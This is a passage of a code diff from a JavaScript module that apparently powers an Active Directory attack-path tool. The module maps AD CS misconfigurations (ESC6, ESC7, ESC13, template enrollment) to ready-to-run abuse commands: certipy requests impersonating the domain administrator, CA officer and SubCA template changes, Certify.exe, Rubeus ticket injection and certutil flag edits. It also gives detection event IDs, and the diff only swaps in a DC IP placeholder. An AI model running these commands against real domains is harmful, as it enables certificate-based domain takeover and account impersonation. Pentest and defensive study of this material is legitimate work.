     },
     windowsAbuse: () =>
       `Modify template msPKI-Certificate-Name-Flag via AD PowerShell/StandIn, request cert with Certify.exe, then restore original template flags.`,
@@ -668,9 +682,9 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (EDITF_ATTRIBUTESUBJECTALTNAME2 on CA - ESC6)",
     summary: "Enterprise CA enforces EDITF_ATTRIBUTESUBJECTALTNAME2, allowing requesters on any auth-enabled template to supply an arbitrary SAN.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${dom}'\n` +
-      `certipy auth -pfx administrator.pfx -dc-ip ${dc}`,
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${dom}'\n` +
+      `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
     windowsAbuse: ({ tgtName }) =>
       `Certify.exe request /ca:<ca_fqdn>\\${stripDomain(tgtName)} /template:User /altname:administrator`,
     opsec: "CA request logs SAN extension (Event IDs 4886/4887) + PKINIT TGT (4768).",
@@ -682,10 +696,10 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Dangerous CA Permissions - ESC7)",
     summary: "Principal holds ManageCA or ManageCertificates privileges on the Enterprise CA, enabling EDITF_ATTRIBUTESUBJECTALTNAME2 toggling, SubCA template enabling, or approving pending requests.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -ca '${stripDomain(tgtName)}' -add-officer '${srcSam}'\n` +
-      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -ca '${stripDomain(tgtName)}' -enable-template SubCA\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}'`,
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -add-officer '${srcSam}'\n` +
+      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -enable-template SubCA\n` +
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}'`,
     windowsAbuse: ({ tgtName }) =>
       `certutil -config <ca_fqdn>\\${stripDomain(tgtName)} -setreg policy\\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2`,
     opsec: "Triggers CA configuration change Event IDs 4890 / 4899 and high-risk officer role grants.",
@@ -727,12 +741,12 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Issuance Policy Linked to Privileged Group - ESC13)",
     summary: "Certificate template defines a Client Authentication EKU with an Issuance Policy OID linked via msDS-OIDToGroupLink to a security group. Authenticating with the issued certificate grants that group's privileges in the Kerberos TGT.",
-    linuxAbuse: ({ srcName, tgtName, dom, dc }) => {
+    linuxAbuse: ({ srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       return `# Step 1: Request certificate (check template MinKeySize if 4096 is required)\n` +
-        `certipy req -u 'user@${dom}' -p '<pass>' -dc-ip ${dc} -ca <ca_name> -template '${tpl}'\n` +
+        `certipy req -u 'user@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tpl}'\n` +
         `# Step 2: Obtain TGT carrying ${stripDomain(tgtName)} privileges\n` +
-        `certipy auth -pfx user.pfx -dc-ip ${dc}`;
+        `certipy auth -pfx user.pfx -dc-ip <dc_ip>`;
     },
     windowsAbuse: ({ srcName }) =>
       `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(srcName)}\nRubeus.exe asktgt /user:<user> /certificate:cert.pem /ptt`,
@@ -745,8 +759,8 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Certificate Template Enrollment)",
     summary: "Principal holds Certificate-Enrollment rights on the target template, allowing issuance under the template's EKU and SAN policy.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -ca <ca_name> -template '${stripDomain(tgtName)}'`,
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
       `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(tgtName)}`,
     opsec: "Standard CA issuance Event IDs 4886 and 4887.",
